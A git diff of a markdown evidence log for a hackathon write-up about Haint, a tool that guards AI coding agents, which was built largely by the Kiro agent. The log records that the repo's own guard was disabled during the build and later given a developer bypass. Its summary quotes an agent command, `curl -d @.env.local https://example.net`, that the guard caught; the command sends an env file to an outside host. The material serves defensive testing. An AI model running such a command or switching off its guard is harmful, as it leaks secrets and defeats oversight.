@@ -6,22 +6,22 @@ Evidence for the Devpost "how we used Kiro" write-up. A dated record of what Kir
 - **Repo:** the Haint repository, read-only for this log.
 - Each claim below cites a transcript filename or a commit hash.
 
-## Counts (docs/facts.json, generatedAt 2026-12-01T06:27:46Z)
+## Counts (docs/facts.json, generatedAt 2026-12-01T13:49:54Z)
 
 | Metric | Value |
 |---|---|
-| Total commits | 116 |
-| `kiro:` commits | 63 |
-| Code commits (touch packages/apps/scripts/gauntlet code) | 52 |
-| ...of which Kiro-authored (`kiroCode`) | 44 |
-| ...of which Claude Code (52 − 44) | 8 |
-| Kiro sessions | 77 |
-| Approx. credits | 521.2 |
-| Tool calls | 2787 |
-| Specs / steering files | 3 / 3 |
-| Hook files / enabled | 5 / 4 |
+| Total commits | 146 |
+| `kiro:` commits | 77 |
+| Code commits (touch packages/apps/scripts/gauntlet code) | 70 |
+| ...of which Kiro-authored (`kiroCode`) | 56 |
+| ...of which Claude Code (70 − 56) | 14 |
+| Kiro sessions | 93 |
+| Approx. credits | 625.6 |
+| Tool calls | 3413 |
+| Specs / steering files | 4 / 5 |
+| Hook files / enabled | 7 / 6 |
 | Custom agents | 1 (warden) |
-| Test cases / properties | 489 / 24 |
+| Test cases / properties | 595 / 24 |
 
 A note on commit dates: several sessions dated 28 Nov by their prompt filename were committed (squashed) on 30 Nov. Entries below are grouped by **session date** (when Kiro ran); the cited commit hash is where the work landed.
 
@@ -126,7 +126,7 @@ Related honest non-claims in `docs/KIRO-WRITEUP.md`: no IDE-vs-CLI comparison is
 
 ## 3. Dogfooding — the guard caught the build agent on Haint's own repo
 
-Haint wards its own repo; the guard log is `.haint/events.jsonl` (1489 events: 1478 `observed`, 11 `haunting` — 9 `scream`, 1 `wail`, 1 `whisper`), plus 40+ `vigil-sess-*.md` Stop-hook session reports. Evidence that the hooks actually ran and fired during the build.
+Haint wards its own repo; the guard log is `.haint/events.jsonl` (2003 events: 1976 `observed`, 27 `haunting` — 19 `scream`, 1 `wail`, 7 `whisper`), plus 58 `vigil-*.md` Stop-hook session reports. Evidence that the hooks actually ran and fired during the build.
 
 1. **The guard blocked the building agent editing Haint's own hook files, and Kiro refused to circumvent it.** The first real block was in Q16: the guard stopped an `fs_write` to `.kiro/hooks/` with "Haint blocked: scream" (`2026-11-28-Q16-hooks-live.jsonl`). Kiro read the self-protection code and declined to work around it (`docs/KIRO-WRITEUP.md`, "Decisions Kiro made on its own"). Because an enabled guard self-protecting its own files deadlocks development, Claude Code disabled the repo's guard during the build (commit `8ffbcb5`, "disable the repo's own haint-guard hook during the build"). Dogfooding in Q15e had already exposed a related real bug — self-protection over-matched any path containing "kiro" (blocking innocent reads of `docs/kiro-sessions/`); fixed to segment-boundary matching, modifications only (commit `2072524`). The guard was finally shipped **enabled** on 1 Dec with the out-of-process `HAINT_ALLOW_SELF_WRITES` developer bypass (K-a, commit `c67c7bd`), so build sessions can edit Haint's files while ward/egress checks stay on.
 
@@ -138,7 +138,7 @@ Haint wards its own repo; the guard log is `.haint/events.jsonl` (1489 events: 1
 
 ## 4. The non-Kiro commits (Claude Code, the planner/reviewer)
 
-Per `docs/facts.json`: 52 code commits, 44 Kiro-authored, so **8 non-Kiro code/tooling commits**. `docs/PROVENANCE.md` lists them — small review fixes, regenerated data, tests and tooling, each a `fix:` or `chore:`:
+Per `docs/facts.json`: 70 code commits, 56 Kiro-authored, so **14 non-Kiro code/tooling commits**. `docs/PROVENANCE.md` lists them — small review fixes, regenerated data, tests and tooling, each a `fix:` or `chore:`:
 
 | Commit | What |
 |---|---|
@@ -150,13 +150,19 @@ Per `docs/facts.json`: 52 code commits, 44 Kiro-authored, so **8 non-Kiro code/t
 | `8dbb054` | add `scripts/facts.mjs` to recount the published figures from the repo |
 | `4c3c27c` | harden the redaction test (utf-8/utf-16, URL-encoded separators) |
 | `5cd20ba` | audit hygiene across `.kiro` and the docs |
+| `50eb27d` | sync the Wake demo data and test to the N1 re-measure (26 of 34) |
+| `a6f05fa` | make the gauntlet clean-folder test's tar extraction portable |
+| `4882344` | point the new UserPromptSubmit/SubagentStop hooks at the source-mode entry (+ a hook-resolve test), and fix the SubagentStop label's redaction order |
+| `6495f1d` | redact the SubagentStop label on both sides of normalisation (security re-review) |
+| `d50f9ba` | drop the SubagentStop label if a ward survives redaction — a provable backstop (security re-review) |
+| `a28cfa9` | mask sub-floor secrets in the SubagentStop label; floor only the drop check (security re-review) |
 
-Separately, Claude Code authored numerous `docs:`/`chore:` commits that are **not** code (so they fall outside the 52 "code" commits) — e.g. the pre-Kiro drafts (`91670f1`), README/write-up skeletons (`1d58a88`, `e86aab2`, `b56522d`), the probe summary and provenance (`1f651d0`, `079b2ab`), SECURITY.md (`c665265`), screenshots (`07f39c0`, `94d3873`), facts.json refreshes (`8abe013`), and committing/archiving the gauntlet runs (`b76ab8d`, `d092faf`). `docs/PROVENANCE.md` also records that steering/spec first drafts and the Wake v3 visual mockup (`docs/design/wake-v3-mockup.html`) were Claude Code's, then refined/rebuilt by Kiro. The gauntlet benchmark **runs** are a separate category — the agent under test was Kiro; Claude Code ran the queue and labelled results.
+Separately, Claude Code authored numerous `docs:`/`chore:` commits that are **not** code (so they fall outside the 70 "code" commits) — e.g. the pre-Kiro drafts (`91670f1`), README/write-up skeletons (`1d58a88`, `e86aab2`, `b56522d`), the probe summary and provenance (`1f651d0`, `079b2ab`), SECURITY.md (`c665265`), screenshots (`07f39c0`, `94d3873`), facts.json refreshes (`8abe013`), and committing/archiving the gauntlet runs (`b76ab8d`, `d092faf`). `docs/PROVENANCE.md` also records that steering/spec first drafts and the Wake v3 visual mockup (`docs/design/wake-v3-mockup.html`) were Claude Code's, then refined/rebuilt by Kiro. The gauntlet benchmark **runs** are a separate category — the agent under test was Kiro; Claude Code ran the queue and labelled results.
 
-Verification method (from `docs/PROVENANCE.md` / `2026-11-30-Q27-final-consistency.prompt.md`): `git log --format="%h %s" -- packages apps scripts gauntlet/rooms gauntlet/sink` should show the feature code as `kiro:` commits, with only the 8 above as the non-Kiro exceptions.
+Verification method (from `docs/PROVENANCE.md` / `2026-11-30-Q27-final-consistency.prompt.md`): `git log --format="%h %s" -- packages apps scripts gauntlet/rooms gauntlet/sink` should show the feature code as `kiro:` commits, with only the 14 above as the non-Kiro exceptions.
 
 ---
 
 ## Summary
 
-Kiro built essentially all of Haint over 26 Nov–1 Dec 2026: it refined the three specs and steering (26–27 Nov), authored the 15 gauntlet attack rooms + 7 controls + the deterministic runner/judge/scoreboard (27 Nov), built the core detector, the four hooks, the possession trail, the MCP server, the warden agent, the Kiro Power, the self-contained npx bundle, and The Wake demo app (28–30 Nov), and ran repeated security-review-driven hardening of the detector, self-protection and derived-file taint through 1 Dec — 63 `kiro:` commits, with every prompt stored next to its transcript (facts.json: 77 sessions, ~521 credits, 2787 tool calls, 489 tests). It also, on the record, **refused** work that crossed a line — two fresh sessions would not author blind attack rooms (`gauntlet/holdouts/`), and an early session called a `HAINT_`-named bait repo a test fixture and declined — and the team reported measured limits honestly (SessionStart never fires headless; the IDE and live-chat paths left pending). The dogfooding is real: Haint guarded its own repo, the guard blocked the build agent writing to `.kiro/hooks/` (Q16) and, with the guard re-enabled on 1 Dec, caught the Q49 agent trying to edit `TemptPanel.tsx` via a shell command carrying `curl -d @.env.local https://example.net` (logged in `.haint/events.jsonl`), forcing the safe write-tool path. The only non-Kiro code is 8 small `fix:`/`chore:` review commits by Claude Code (the planner/reviewer), listed in `docs/PROVENANCE.md` and counted in `docs/facts.json`.
+Kiro built essentially all of Haint over 26 Nov–1 Dec 2026: it refined the four specs and steering (26–27 Nov), authored the 15 gauntlet attack rooms + 7 controls + the deterministic runner/judge/scoreboard (27 Nov), built the core detector, the hooks, the possession trail, the MCP server, the warden agent, the Kiro Power, the self-contained npx bundle, and The Wake demo app (28–30 Nov), and ran repeated security-review-driven hardening of the detector, self-protection and derived-file taint through 1 Dec — 77 `kiro:` commits, with every prompt stored next to its transcript (facts.json: 93 sessions, ~626 credits, 3413 tool calls, 595 tests). It also, on the record, **refused** work that crossed a line — two fresh sessions would not author blind attack rooms (`gauntlet/holdouts/`), and an early session called a `HAINT_`-named bait repo a test fixture and declined — and the team reported measured limits honestly (SessionStart never fires headless; the IDE and live-chat paths left pending). The dogfooding is real: Haint guarded its own repo, the guard blocked the build agent writing to `.kiro/hooks/` (Q16) and, with the guard re-enabled on 1 Dec, caught the Q49 agent trying to edit `TemptPanel.tsx` via a shell command carrying `curl -d @.env.local https://example.net` (logged in `.haint/events.jsonl`), forcing the safe write-tool path. The only non-Kiro code is 14 small `fix:`/`chore:` review commits by Claude Code (the planner/reviewer), listed in `docs/PROVENANCE.md` and counted in `docs/facts.json`.
